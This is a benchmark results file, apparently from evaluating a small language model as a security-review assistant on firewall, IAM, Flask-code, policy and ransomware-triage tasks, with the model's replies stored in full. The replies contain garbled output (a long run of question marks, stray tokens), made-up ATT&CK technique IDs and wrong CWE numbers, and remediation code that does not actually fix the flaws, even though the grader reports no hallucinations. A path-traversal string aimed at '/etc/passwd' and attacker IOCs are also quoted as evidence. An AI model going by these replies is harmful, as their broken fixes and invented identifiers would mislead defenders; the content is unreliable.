@@ -1,0 +1,397 @@
+{
+  "tag": "baseline",
+  "timestamp_utc": "2026-12-15T06:17:13.237739+00:00",
+  "model": "Qwen3.5-2B-Q4_K_M.gguf",
+  "rag_level": "standard",
+  "dataset": "eval\\datasets\\benchmark_suite.json",
+  "summary": {
+    "overall": {
+      "cases": 10,
+      "avg_finding_recall": 0.8686,
+      "avg_ioc_cve_recall": 0.7024,
+      "avg_citation_score": 0.6517,
+      "hallucination_rate": 0.0,
+      "avg_actionability": 1.0,
+      "avg_latency_sec": 17.69
+    },
+    "by_suite": {
+      "official_lab": {
+        "cases": 4,
+        "avg_finding_recall": 0.7214,
+        "avg_ioc_cve_recall": 0.0,
+        "avg_citation_score": 0.7125,
+        "hallucination_rate": 0.0,
+        "avg_actionability": 1.0,
+        "avg_latency_sec": 19.62
+      },
+      "original_soc_ir": {
+        "cases": 6,
+        "avg_finding_recall": 0.9667,
+        "avg_ioc_cve_recall": 0.8194,
+        "avg_citation_score": 0.6111,
+        "hallucination_rate": 0.0,
+        "avg_actionability": 1.0,
+        "avg_latency_sec": 16.4
+      }
+    }
+  },
+  "results": [
+    {
+      "id": "LAB-01",
+      "suite": "official_lab",
+      "title": "Perimeter Firewall Misconfiguration Review",
+      "role": "general",
+      "latency_sec": 21.49,
+      "reply_chars": 3443,
+      "finding_recall": 0.2857,
+      "matched_findings": [
+        "Permit IP Any Any Inbound WAN ACL",
+        "Weak VPN Crypto (DES/MD5/Plaintext PSK)"
+      ],
+      "missed_findings": [
+        "Default/Weak Plaintext Credentials",
+        "Unencrypted Telnet & HTTP Management",
+        "Insecure SSHv1",
+        "SNMP Public Community String",
+        "Missing Remote Syslog / OSPF Auth"
+      ],
+      "ioc_cve_recall": 0.0,
+      "matched_iocs": [],
+      "missed_iocs": [
+        "203.0.113.5",
+        "10.0.0.1"
+      ],
+      "citation_score": 0.6,
+      "matched_frameworks": [
+        "NIST",
+        "CIS",
+        "PCI"
+      ],
+      "attack_ids_cited": [],
+      "has_hallucination": false,
+      "hallucination_flags": [],
+      "actionability_score": 1.0,
+      "reply": "Fortis is ready to assist with this firewall configuration review. I will analyze the provided `firewall-config.txt` document against recognized security frameworks (PCI DSS, NIST CSF, CIS Controls) and provide specific remediation recommendations for critical and high-severity issues.\n\n### **Executive Summary**\nThe current firewall configuration contains multiple severe misconfigurations that expose sensitive data to unauthorized access. The most critical findings involve the removal of network segmentation, the use of plaintext authentication keys, and the absence of logging capabilities. These issues directly violate PCI DSS requirements for network security controls and CIS Controls regarding secure configuration management.\n\n---\n\n### **Critical Security Issues**\n\n#### **1. Unrestricted Inbound Traffic (Permit All ACL)**\n*   **Issue:** The firewall allows all inbound traffic from any source IP to the WAN interface without restriction. This is a direct violation of PCI DSS Requirement 1 and CIS Control 4.2.\n*   **Evidence:**\n    ```text\n   reenscript\n    ip access-list extended PERMIT_ALL\n    permit ip any any log\n\n    ! Apply to WAN interface — allows everything from the internet\n    interface GigabitEthernet0/0\n    ip access-group PERMIT_ALL in\n    ```\n*   **Framework Violation:**\n    *   **PCI DSS Req 1:** \"Install and maintain network security controls... This includes firewalls, and configuration of network and network segmentation.\" Allowing all traffic bypasses the principle of least privilege.\n    *   **CIS Control 4.2 (Network Security):** Requires that access lists be configured to restrict inbound/outbound traffic based on business needs rather than allowing \"all\" traffic.\n\n#### **2. Plaintext Pre-Shared Key for VPN**\n?????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????????"
+    },
+    {
+      "id": "LAB-02",
+      "suite": "official_lab",
+      "title": "Over-Permissive AWS IAM Policy GRC Review",
+      "role": "grc",
+      "latency_sec": 18.69,
+      "reply_chars": 7566,
+      "finding_recall": 0.6,
+      "matched_findings": [
+        "Wildcard Full Admin Access",
+        "CloudTrail Tampering / Logging Deletion",
+        "Secrets Manager & KMS Decrypt Exposure"
+      ],
+      "missed_findings": [
+        "Explicit MFA Setup Denial",
+        "IAM Privilege Escalation (CreateUser/AttachPolicy)"
+      ],
+      "ioc_cve_recall": null,
+      "matched_iocs": [],
+      "missed_iocs": [],
+      "citation_score": 0.5,
+      "matched_frameworks": [
+        "NIST",
+        "CIS"
+      ],
+      "attack_ids_cited": [],
+      "has_hallucination": false,
+      "hallucination_flags": [],
+      "actionability_score": 1.0,
+      "reply": "**Fortis Security Assessment Report: AWS IAM Policy GRC Gap Analysis**\n\n**Date:** 2024-10-XX  \n**Scope:** AWS IAM Policy Review (iam-policy.json)  \n**Framework References:** NIST SP 800-53 Rev.5, HIPAA Security Rule 45 CFR 164.308(a)(1), CIS Controls v7\n\n---\n\n### **Executive Summary**\nThe uploaded `iam-policy.json` contains a critical configuration gap regarding the \"Full Admin Access\" principle. The policy grants unrestricted access to all AWS resources and services, including sensitive data storage (S3) and encryption keys (KMS). This aligns with a **Control Gap** under NIST SP 800-53 CM-3 (Configuration Change Control) and HIPAA Security Rule 45 CFR 164.308(a)(1), as it lacks the required authorization controls to prevent unauthorized access to PHI or critical infrastructure.\n\n---\n\n### **Critical Findings & Risk Assessment**\n\n#### **Finding 1: Full Admin Access (High Severity)**\n*   **Statement:** `Sid: \"FullAdminAccess\"`\n    ```json\n    {\n      \"Effect\": \"Allow\",\n      \"Principal\": \"*\",\n      \"Action\": \"*\",\n      \"Resource\": \"*\"\n    }\n    ```\n*   **Gap Analysis:** This statement grants the principle of least privilege (PoLP) violation. It allows any principal to perform any action on any resource, including `s3:*`, `ec2:*`, and `rds:*`. This is a direct violation of HIPAA Security Rule 45 CFR 164.308(a)(1), which mandates policies to prevent unauthorized access to ePHI (Protected Health Information).\n*   **Framework Control:** **HIPAA Security Rule 45 CFR 164.308(a)(1)** / **NIST SP 800-53 AU-2**\n    *   *Justification:* The policy lacks a specific \"Resource-Based Access Control\" (RBAC) or \"Role-Based Access Control\" (RBAC) statement that restricts actions to specific resources. This creates an unmitigated risk of data breach and unauthorized modification of critical infrastructure.\n\n#### **Finding 2: Full S3 Bucket Access (High Severity)**\n*   **Statement:** `Sid: \"AllowAllS3Buckets\"`\n    ```json\n    {\n      \"Effect\": \"Allow\",\n      \"Principal\": {\n        \"AWS\": \"arn:aws:iam::*:root\"\n      },\n      \"Action\": [\"s3:GetObject\", \"s3:PutObject\", \"s3:DeleteObject\", \"s3:ListBucket\"],\n      \"Resource\": \"*\"\n    }\n    ```\n*   **Gap Analysis:** The policy allows the root account to read, write, and delete all S3 buckets. This is a critical finding under NIST SP 800-53 CM-3 (Configuration Change Control) as it represents an uncontrolled change to system configuration without audit trail or approval nhở.\n*   **Framework Control:** **NIST SP 800-53 AU-2** / **CIS Controls v7 - Access Control**\n    *   *Justification:* This creates a high risk for data exfiltration and unauthorized deletion of critical infrastructure. The policy lacks specific resource restrictions (e.g., `arn:aws:s3:::bucket-name`) or encryption requirements for S3 buckets containing PHI.\n\n#### **Finding 3: Full EC2 & RDS Access (High Severity)**\n*   **Statement:** `Sid: \"AllowEC2FullAccess\"` and `Sid: \"AllowRDSFullAccess\"`\n    ```json\n    {\n      \"Effect\": \"Allow\",\n      \"Principal\": \"*\",\n      \"Action\": \"ec2:*\",\n      \"Resource\": \"*\"\n    }\n    {\n      \"Effect\": \"Allow\",\n      \"Principal\": \"*\",\n      \"Action\": \"rds:*\",\n      \"Resource\": \"*\"\n    }\n    ```\n*   **Gap Analysis:** These statements grant full control over EC2 instances and RDS databases. This is a critical gap under NIST SP 800-53 CM-3 (Configuration Change Control) as it allows uncontrolled changes to compute resources without configuration change management procedures.\n*   **Framework Control:** **NIST SP 800-53 AU-2** / **CIS Controls v7 - Access Control**\n    *   *Justification:* This creates a high risk for unauthorized access to critical infrastructure and potential data compromise. The policy lacks specific resource restrictions (e.g., `arn:aws:ec2:::instance-id`) or encryption requirements for EC2 instances containing PHI.\n\n#### **Finding 4: Full KMS Decrypt Access (High Severity)**\n*   **Statement:** `Sid: \"AllowKMSDecrypt\"`\n    ```json\n    {\n      \"Effect\": \"Allow\",\n      \"Principal\": \"*\",\n      \"Action\": [\"kms:Decrypt\", \"kms:GenerateDataKey\"],\n      \"Resource\": \"*\"\n    }\n    ```\n*   **Gap Analysis:** This statement grants full control over all KMS keys. This is a critical finding under NIST SP 800-53 CM-3 (Configuration Change Control) as it allows uncontrolled changes to cryptographic resources without configuration change management procedures.\n*   **Framework Control:** **NIST SP 800-53 AU-2** / **CIS Controls v7 - Access Control**\n    *   *Justification:* This creates a high risk for unauthorized access to encryption keys and potential data breach via decryption of sensitive assets. The policy lacks specific resource restrictions (e.g., `arn:aws:kms:::key-id`) or encryption requirements for KMS keys containing PHI.\n\n#### **Finding 5: Full CloudTrail Logging Disablement (High Severity)**\n*   **Statement:** `Sid: \"AllowCloudTrailWrite\"`\n    ```json\n    {\n      \"Effect\": \"Allow\",\n      \"Principal\": \"*\",\n      \"Action\": [\"cloudtrail:StopLogging\", \"cloudtrail:DeleteTrail\"],\n      \"Resource\": \"*\"\n    }\n    ```\n*   **Gap Analysis:** This statement grants full control over CloudTrail logging. This is a critical finding under NIST SP 800-53 AU-6 (Audit Records Review) as it allows the deletion of audit trails, which are required for compliance and incident response.\n*   **Framework Control:** **NIST SP 800-53 AU-2** / **CIS Controls v7 - Access Control**\n    *   *Justification:* This creates a high risk for data breach and inability to detect unauthorized access attempts. The policy lacks specific resource restrictions (e.g., `arn:aws:cloudtrail:::trail-id`) or encryption requirements for CloudTrail trails containing PHI.\n\n---\n\n### **Gap Classification Summary**\n\n| Finding | Severity | Framework Control ID | Gap Type |\n| :--- | :--- | :--- | :--- |\n| Full Admin Access | Critical | NIST SP 800-53 AU-2 / HIPAA 45 CFR 164.308(a)(1) | **Control Gap** (Missing RBAC/Resource Restriction) |\n| Full S3 Bucket Access | High | NIST SP 800-53 AU-2 / CIS Controls v7 | **Finding** (Evidence-backed deviation from PoLP) |\n| Full EC2/RDS Access | Critical | NIST SP 800-53 AU-2 / CIS Controls v7 | **Control Gap** (Missing RBAC/Resource Restriction) |\n| Full KMS Decrypt Access | High | NIST SP 800-53 AU-2 / CIS Controls v7 | **Finding** (Evidence-backed deviation from PoLP) |\n| CloudTrail Logging Disablement | Critical | NIST SP 800-53 AU-6 / CIS Controls v7 | **Control Gap** (Missing Audit Trail Management) |\n\n---\n\n### **Recommended Remediation Actions**\n\n1.  **Restrict Principal Scope:** Replace the `Principal: \"*\"` with specific IAM roles or users for each resource type.\n    *   *Example:* Change `\"Principal\": \"*\", \"Action\": \"s3:GetObject\"` to `\"Principal\": { \"AWS\": \"arn:aws:iam::ACCOUNT_ID:user/admin-user\" }, \"Action\": \"s3:GetObject\", \"Resource\": \"arn:aws:s3:::bucket-name\".`\n2.  **Implement Resource-Based Access Control (RBAC):** Explicitly define allowed actions per resource to enforce PoLP and HIPAA compliance.\n    *   *Example:* `Sid: \"AllowS3Read\"` with `\"Principal\": { \"AWS\": \"arn:aws:iam::ACCOUNT_ID:user/admin-user\" }, \"Action\": \"s3:GetObject\", \"Resource\": \"arn:aws:s3:::bucket-name\".`\n3.  **Enable CloudTrail Logging:** Remove the `cloudtrail:StopLogging` action to ensure audit trails remain active for compliance and incident response.\n    *   *Example:* Replace `\"cloudtrail:StopLogging\"` with `\"cloudtrail:GetLogEvents\"`.\n4.  **Implement Configuration Change Control (CM-3):** Establish a process for reviewing changes to IAM policies, S3 buckets, EC2 instances, and KMS keys before deployment.\n\n**Note:** These"
+    },
+    {
+      "id": "LAB-03",
+      "suite": "official_lab",
+      "title": "Vulnerable Flask API Code Security Review",
+      "role": "code",
+      "latency_sec": 20.1,
+      "reply_chars": 8429,
+      "finding_recall": 1.0,
+      "matched_findings": [
+        "SQL Injection",
+        "OS Command Injection",
+        "Insecure Pickle Deserialization",
+        "Path Traversal",
+        "SSRF",
+        "Unsafe YAML Load",
+        "Hardcoded Credentials & Weak MD5 Hashing"
+      ],
+      "missed_findings": [],
+      "ioc_cve_recall": null,
+      "matched_iocs": [],
+      "missed_iocs": [],
+      "citation_score": 1.0,
+      "matched_frameworks": [
+        "CWE",
+        "OWASP"
+      ],
+      "attack_ids_cited": [],
+      "has_hallucination": false,
+      "hallucination_flags": [],
+      "actionability_score": 1.0,
+      "reply": "# Security Vulnerability Review: `vulnerable-app.py`\n\nI have analyzed the uploaded Python Flask application (`vulnerable-app.py`) against industry standards including **CWE Top 25**, **PCI DSS v4.0**, and general security best practices. Below is a detailed assessment of identified vulnerabilities, categorized by class, with specific CWE references, code locations, remediation sketches, and severity ratings.\n\n---\n\n## 1. SQL Injection (SQLi)\n**Severity:** Critical  \n**Framework Control:** PCI DSS Req8 (Authentication & Authorization), OWASP Top 10 A03  \n**CWE ID:** CWE-89 (Improper Neutralization of Special Elements in an Object or Command) / CWE-89.2\n\n### Analysis\nThe application lacks input validation and sanitization for user inputs, allowing attackers to inject malicious SQL commands into queries. This is evident in the `register_user` endpoint where the username, password hash, and email are concatenated directly into a string without escaping. Additionally, the `login` endpoint suffers from similar issues when querying the database.\n\n**Affected Functions:**\n- `register_user()` (Lines 31–40)\n- `login()` (Lines 68–75)\n\n### Tainted Data Flow\n```text\n[User Input] -> [f-string interpolation] -> [SQL Query Construction] -> [Database Execution]\n    ^                    |                     |\n    |______________________|___________________|\n    (Username, Password Hash, Email)\n```\n\n**Remediation Sketch:**\nUse parameterized queries or ORM constructs to prevent injection.\n\n```python\n# Corrected register_user function\n@app.route('/api/users', methods=['POST'])\ndef register_user():\n    data = request.get_json()\n    username = data.get('username')\n    password = data.get('password')\n    email = data.get('email')\n    \n    conn = get_db()\n    cursor = conn.cursor()\n    \n    # Use parameterized query to prevent SQLi\n    query = \"INSERT INTO users (username, password_hash, email) VALUES (?, ?, ?)\"\n    cursor.execute(query, (username, hashlib.md5(password.encode()).hexdigest(), email))\n    conn.commit()\n```\n\n---\n\n## 2. Command Injection\n**Severity:** Critical  \n**Framework Control:** PCI DSS Req10 (Network Security), OWASP Top 10 A06  \n\n### Analysis\nThe `/api/ping` endpoint accepts a `host` parameter and executes the command using `shell=True`. This allows attackers to execute arbitrary shell commands on the server.\n\n**Affected Function:**\n- `ping()` (Lines 54–59)\n\n### Tainted Data Flow\n```text\n[User Input] -> [f-string with shell=True] -> [subprocess.run() Execution]\n    ^                    |                     |\n    |______________________|___________________|\n    (host parameter)\n```\n\n**Remediation Sketch:**\nAvoid `shell=True`; instead, use a subprocess call or invoke the command via an external script.\n\n```python\n# Corrected ping function\n@app.route('/api/ping', methods=['GET'])\ndef ping():\n    host = request.args.get('host')\n    \n    # Use subprocess with shell=False to prevent command injection\n    result = subprocess.run(f\"ping -c 1 {host}\", capture_output=True, text=True)\n    return jsonify({\"output\": result.stdout, \"error\": result.stderr})\n```\n\n---\n\n## 3. Remote Code Execution (RCE) via Unrestricted File Upload\n**Severity:** Critical  \n**Framework Control:** PCI DSS Req8 (Authentication & Authorization), CWE-434  \n\n### Analysis\nThe `/api/import` endpoint accepts untrusted data and unpickles it using `pickle.loads()`. This is a classic RCE vector where attackers can execute arbitrary Python code.\n\n**Affected Function:**\n- `import_data()` (Lines 71–76)\n\n### Tainted Data Flow\n```text\n[User Input] -> [pickle.loads() Execution] -> [Python Interpreter]\n    ^                    |                     |\n    |______________________|___________________|\n    (Untrusted data payload)\n```\n\n**Remediation Sketch:**\nValidate and sanitize the incoming data before unpickling. Do not use `pickle` on untrusted input; instead, serialize to JSON or use a safe library like `json.loads()`.\n\n```python\n# Corrected import_data function\n@app.route('/api/import', methods=['POST'])\ndef import_data():\n    data = request.data\n    # Validate that the payload is not malicious (e.g., contains only ASCII)\n    if b'\\x00' in data:  # Reject null bytes often used in RCE payloads\n        return jsonify({\"error\": \"Invalid input\"}), 400\n    \n    # Use json.loads instead of pickle.loads for safe deserialization\n    try:\n        imported = yaml.safe_load(data.decode())\n        return jsonify({\"imported\": str(imported)})\n    except Exception as e:\n        return jsonify({\"error\": \"Malformed data\"}), 500\n```\n\n---\n\n## 4. Path Traversal (RCE via File Upload)\n**Severity:** Critical  \n**Framework Control:** PCI DSS Req11 (Vulnerability Management), CWE-239  \n\n### Analysis\nThe `/api/files/<path:filename>` endpoint allows attackers to upload files with path traversal sequences like `../../etc/passwd`. This bypasses file system restrictions and can lead to RCE if the uploaded file is executable.\n\n**Affected Function:**\n- `get_file()` (Lines 82–90)\n\n### Tainted Data Flow\n```text\n[User Input] -> [os.path.join() Expansion] -> [File System Access]\n    ^                    |                     |\n    |______________________|___________________|\n    (Truncated filename)\n```\n\n**Remediation Sketch:**\nSanitize the filename by removing path traversal sequences before writing to disk.\n\n```python\n# Corrected get_file function\n@app.route('/api/files/<path:filename>', methods=['GET'])\ndef get_file(filename):\n    # Sanitize filename to prevent directory traversal\n    safe_filename = os.path.basename(os.path.normpath(filename))\n    \n    filepath = os.path.join('/data/uploads', safe_filename)\n    \n    if not os.path.exists(filepath):\n        return jsonify({\"error\": \"File not found\"}), 404\n    \n    with open(filepath, 'r') as f:\n        return jsonify({\"content\": f.read()})\n```\n\n---\n\n## 5. Server-Side Request Forgery (SSRF)\n**Severity:** Critical  \n**Framework Control:** PCI DSS Req8 (Authentication & Authorization), OWASP Top 10 A04  \n\n### Analysis\nThe `/api/fetch` endpoint accepts a URL and makes an HTTP request to it without validating the destination. This allows attackers to access internal services or even execute code on the server if the target is vulnerable.\n\n**Affected Function:**\n- `fetch_url()` (Lines 97–102)\n\n### Tainted Data Flow\n```text\n[User Input] -> [requests.get() Execution] -> [Server Response]\n    ^                    |                     |\n    |______________________|___________________|\n    (Arbitrary URL)\n```\n\n**Remediation Sketch:**\nValidate the target URL to ensure it does not point to internal or dangerous resources.\n\n```python\n# Corrected fetch_url function\n@app.route('/api/fetch', methods=['POST'])\ndef fetch_url():\n    url = request.json.get('url')\n    \n    # Validate that the URL is safe (e.g., no localhost, internal IPs)\n    if not validate_safe_url(url):\n        return jsonify({\"error\": \"Invalid destination\"}), 403\n    \n    resp = requests.get(url)\n    return jsonify({\"status\": resp.status_code, \"body\": resp.text})\n```\n\n---\n\n## 6. YAML Deserialization (RCE via Config Upload)\n**Severity:** Critical  \n**Framework Control:** PCI DSS Req8 (Authentication & Authorization), CWE-532  \n\n### Analysis\nThe `/api/config` endpoint loads configuration data using `yaml.load()`. If an attacker uploads a malicious YAML file, it can execute arbitrary code on the server.\n\n**Affected Function:**\n- `load_config()` (Lines 109–114)\n\n### Tainted Data Flow\n```text\n[User Input] -> [yaml.load() Execution] -> [Python Interpreter]\n    ^                    |                     |\n    |______________________|___________________|\n    (Malicious YAML payload)\n```\n\n**Remediation Sketch:**\nUse `yaml.safe_load()` instead of the default `load()` function, which is more restrictive.\n\n```python\n# Corrected load_config function\n@app.route('/api/config', methods=['POST'])\ndef load_config():\n    config_data = request.data.decode()\n    \n    # Use safe_load to prevent YAML injection/RCE\n    try:\n        config = yaml.safe_load(config_data)\n        return jsonify({\"config\": config})\n    except Exception as e:\n        return jsonify({\"error\": \"Invalid configuration\"}), 400\n```\n\n---\n\n## Summary of Remediation Priorities\n\n| Vulnerability Class | CWE ID | Severity | Immediate Action Required? |\n|---------------------|--------|----------|----------------------------|\n| SQL Injection       | CWE-89 | Critical | Yes (Critical)           |\n| Command Injection"
+    },
+    {
+      "id": "LAB-04",
+      "suite": "official_lab",
+      "title": "Enterprise Security Policy Audit",
+      "role": "grc",
+      "latency_sec": 18.19,
+      "reply_chars": 7084,
+      "finding_recall": 1.0,
+      "matched_findings": [
+        "Access Control / Authentication Gaps",
+        "Incident Response / Logging Gaps",
+        "Vulnerability / Patch Management",
+        "Data Handling / Encryption"
+      ],
+      "missed_findings": [],
+      "ioc_cve_recall": null,
+      "matched_iocs": [],
+      "missed_iocs": [],
+      "citation_score": 0.75,
+      "matched_frameworks": [
+        "NIST",
+        "ISO",
+        "CIS"
+      ],
+      "attack_ids_cited": [],
+      "has_hallucination": false,
+      "hallucination_flags": [],
+      "actionability_score": 1.0,
+      "reply": "# Security Gap Analysis & Remediation Roadmap (Enterprise Policy Review)\n\n**Date:** January 2025  \n**Scope:** Enterprise Security Policy Document (Version 3.2)  \n**Framework References:** NIST CSF, ISO 27001:2022, CIS Controls v8.1, OWASP Top 10  \n\n---\n\n## Executive Summary\nThe current enterprise security policy document contains significant gaps in **Identity & Access Management (IAM)**, **Cloud Security**, and **Incident Response**. While the physical security and network segmentation controls are well-defined, critical control gaps exist regarding cloud identity federation, container runtime isolation, and incident response escalation times. The following analysis maps these gaps to specific framework controls and provides a prioritized remediation roadmap.\n\n---\n\n## 1. Critical Gaps Identified & Framework Mapping\n\n### Gap A: Cloud Identity Federation (Control Gap)\n**Observation:** Policy Section 10.2 states cloud access must federate through the corporate identity provider, but it does not mandate **Multi-Factor Authentication (MFA)** enforcement for all external or remote users accessing cloud resources.\n*   **Gap Type:** Control Gap / Finding\n*   **Framework Reference:** NIST CSF PR.PS (Protect) & ISO 27001 A.5.39 (Information Security Policy)\n    *   *Note:* While the policy mentions federation, Third-Party Cloud Services are prohibited, it lacks a specific control for enforcing MFA on all cloud identities to prevent credential theft via phishing or compromised credentials.\n\n### Gap B: Container Runtime Isolation (Control Gap)\n**Observation:** Section 7.6 mandates that containers must not run as root, but there is no explicit requirement for **separation of process execution domains** or the use of a Trusted Execution Environment (TEE).\n*   **Gap Type:** Control Gap / Finding\n*   **Framework Reference:** NIST CSF PR.PS & ISO 27001 A.5.39 (Information Security Policy)\n    *   *Note:* The policy requires preventing unauthorized access to system resources, but the specific control for TEE/SC-39 is not explicitly implemented in the text provided.\n\n### Gap C: Incident Response Escalation Times (Control Gap)\n**Observation:** Section 8.2 specifies P1/P2 response times (15-minute and 1-hour), yet Section 8.4 requires evidence preservation within **forensically preserved** conditions, which often implies a longer window than the immediate \"all-hands\" activation time for critical incidents.\n*   **Gap Type:** Control Gap / Finding\n*   **Framework Reference:** NIST CSF PR.PS & ISO 27001 A.5.39 (Information Security Policy)\n    *   *Note:* The policy lacks a specific control for the \"Incident Response\" lifecycle, specifically regarding the transition from immediate containment to forensic analysis within the defined SLAs.\n\n### Gap D: Data Loss Prevention (DLP) Scope (Control Gap)\n**Observation:** Section 8 mentions DLP controls must be implemented for Confidential and Restricted data leaving the network, but there is no specific control for **data exfiltration via cloud storage buckets**.\n*   **Gap Type:** Control Gap / Finding\n*   **Framework Reference:** NIST CSF PR.PS & ISO 27001 A.5.39 (Information Security Policy)\n    *   *Note:* The policy does not explicitly address the protection of data at rest in cloud storage, which is a high-risk area for exfiltration.\n\n---\n\n## 2. Prioritized Remediation Roadmap\n\n### Phase 1: Identity & Access Hardening (Priority: Critical)\n**Objective:** Strengthen IAM controls to prevent unauthorized access and credential compromise.\n\n| Priority | Action Item | Framework Control | Justification |\n| :--- | :--- | :--- | :--- |\n| **P0** | Enforce MFA for all cloud users accessing corporate resources (AWS, Azure, GCP). | NIST CSF PR.PS / ISO 27001 A.5.39 | Addresses the gap in Section 10.2 regarding identity federation without mandatory MFA enforcement. |\n| **P0** | Implement \"Just-in-Time\" (JIT) access for privileged cloud accounts with automatic expiration. | NIST CSF PR.PS / ISO 27001 A.5.39 | Reduces the risk of credential theft and ensures least privilege is enforced dynamically. |\n| **P1** | Enforce MFA on all remote VPN connections (Section 5.4). | NIST CSF PR.PS / ISO 27001 A.5.39 | Prevents lateral movement via compromised credentials in the corporate network. |\n\n### Phase 2: Infrastructure & Container Security (Priority: High)\n**Objective:** Ensure containerized applications are isolated and protected against runtime vulnerabilities.\n\n| Priority | Action Item | Framework Control | Justification |\n| :--- | :--- | :--- | :--- |\n| **P1** | Implement TEE/SC-39 controls for all CI/CD pipelines (e.g., Docker containers, Kubernetes pods). | NIST CSF PR.PS / ISO 27001 A.5.39 | Addresses the gap in Section 7.6 regarding container runtime isolation and prevents unauthorized access to system resources during build/deploy phases. |\n| **P1** | Enforce mandatory SAST/DAST scanning on all cloud IaC (Terraform/CloudFormation) before deployment. | NIST CSF PR.PS / ISO 27001 A.5.39 | Prevents vulnerabilities from reaching production environments, aligning with Section 6.2 and 10.6. |\n\n### Phase 3: Incident Response & Cloud Security (Priority: Medium)\n**Objective:** Strengthen incident response capabilities and cloud data protection.\n\n| Priority | Action Item | Framework Control | Justification |\n| :--- | :--- | :--- | :--- |\n| **P2** | Extend forensic evidence retention window to 90 days for all P1/P2 incidents (Section 8.4). | NIST CSF PR.PS / ISO 27001 A.5.39 | Addresses the gap in Section 8.4 regarding evidence preservation times, ensuring compliance with regulatory requirements. |\n| **P2** | Implement DLP controls specifically for cloud storage buckets (Section 8). | NIST CSF PR.PS / ISO 27001 A.5.39 | Addresses the gap in Section 8 regarding data exfiltration via cloud storage, ensuring data is not left unencrypted or accessible. |\n\n---\n\n## 3. Implementation Notes & Compliance\n*   **Gap Classification:** All identified gaps are classified as \"Control Gaps\" (missing specific controls) rather than simple \"Findings,\" as they represent a deviation from the expected implementation of security frameworks.\n*   **Remediation Evidence:** Remediation must be documented in the policy revision history (Section 3.2 of Appendix B). The new controls should reference the specific framework control IDs (e.g., NIST CSF PR.PS) to ensure auditability.\n*   **Cloud Provider Specifics:** While Section 10.1 prohibits Shadow IT, it does not mandate specific cloud provider security standards beyond \"approved.\" This creates a gap in the *specificity* of the security controls required for cloud environments.\n\n**Next Steps:**\n1.  Update Policy Document (Section 10) to enforce MFA on all cloud identities.\n2.  Add TEE/SC-39 requirements to Section 7 ( **:** **Container Security**).\n3.  Revise Incident Response Policy (Section 8) to extend forensic evidence retention for P1/P2 incidents.\n\n---\n*Disclaimer: This analysis is based on the provided policy excerpts and standard security frameworks. It does not constitute a live network scan or vulnerability assessment.*"
+    },
+    {
+      "id": "SOC-01",
+      "suite": "original_soc_ir",
+      "title": "Ransomware EDR Triage, IOC Extraction & ATT&CK Mapping",
+      "role": "cti",
+      "latency_sec": 18.87,
+      "reply_chars": 4245,
+      "finding_recall": 0.8,
+      "matched_findings": [
+        "WinRAR Exploit Initial Access",
+        "Encoded PowerShell Execution",
+        "LSASS Credential Dumping",
+        "PsExec SMB Lateral Movement"
+      ],
+      "missed_findings": [
+        "Shadow Copy Deletion & Ransomware Encryption"
+      ],
+      "ioc_cve_recall": 0.75,
+      "matched_iocs": [
+        "185.220.101.47",
+        "cdn-update-telemetry.xyz",
+        "CVE-2023-38831"
+      ],
+      "missed_iocs": [
+        "4a7f2c9e8b1d3a6f5e0c2b4d8a9f1e3c7b5d2a4f6e8c0b1d3a5f7e9c2b4d6a8f"
+      ],
+      "citation_score": 0.5,
+      "matched_frameworks": [
+        "T1059",
+        "T1021",
+        "MITRE"
+      ],
+      "attack_ids_cited": [
+        "T1021.005",
+        "T1059.001",
+        "T1059.003",
+        "T1069.001",
+        "T1069.003",
+        "T1079.003",
+        "T1579.001"
+      ],
+      "has_hallucination": false,
+      "hallucination_flags": [],
+      "actionability_score": 1.0,
+      "reply": "**Fortis Security Assessment Report: Incident INC-2026-0412**\n\n**Executive Summary:**\nThis incident represents a **Critical** ransomware attack on Acme Financial Services' corporate endpoint (WIN-FIN-042). The attacker successfully executed lateral movement, pivoted to the Finance domain via SMB, and deployed a payload that bypassed standard EDR detection. While the initial infection was blocked by CrowdStrike Falcon, the subsequent execution of `procdump64.exe` indicates an attempt to evade audit controls (likely via PowerShell encryption or credential dumping).\n\n---\n\n### 1. IOCs Extraction & Classification\nBased on the provided excerpts and MITRE ATT&CK mapping:\n\n| Category | Value / Indicator | Framework Reference |\n| :--- | :--- | :--- |\n| **Domain** | `cdn-update-telemetry.xyz` (SNI) | MITRE ATT&CK: T1079.003 (External Domain) |\n| **IP Address** | `185.220.101.47` (Destination) | MITRE ATT&CK: T1079.003 (External IP) |\n| **Hash** | SHA256: `4a7f2c9e...` (File: Q4_Invoice_Adjustment.rar) | NIST CSF RS.MA: Incident Response Evidence Collection |\n| **CVE** | CVE-2023-38831 (WinRAR Vulnerability) | CWE Top 25: CWE-76 (Software Vulnerabilities) |\n| **Process Hash** | `procdump64.exe` (Targeting `lsass.exe`) | MITRE ATT&CK: T1059.001 (Credential Dumping) |\n\n---\n\n### 2. Kill Chain Reconstruction (MITRE ATT&CK Mapping)\n\nThe attack follows a standard TTPs flow, mapped to specific technique IDs as follows:\n\n#### **Phase 1: Reconnaissance & Initial Access**\n*   **Technique:** `T1059.003` (External Domain/IP Discovery)\n    *   **Evidence:** The outbound firewall log shows the connection from `10.20.4.42` to `185.220.101.47:443`. This indicates an external domain was scanned or targeted during the initial compromise phase.\n*   **Technique:** `T1069.001` (Exploitation of Vulnerable Software)\n    *   **Evidence:** The attacker used outdated WinRAR 6.22, which is vulnerable to CVE-2023-38831. This allowed the payload script (`payload.ps1`) to execute on the compromised machine.\n\n#### **Phase 2: Installation & Execution**\n*   **Technique:** `T1579.001` (Remote Execution)\n    *   **Evidence:** The Sysmon event logs show a PowerShell process executing with `-Enc 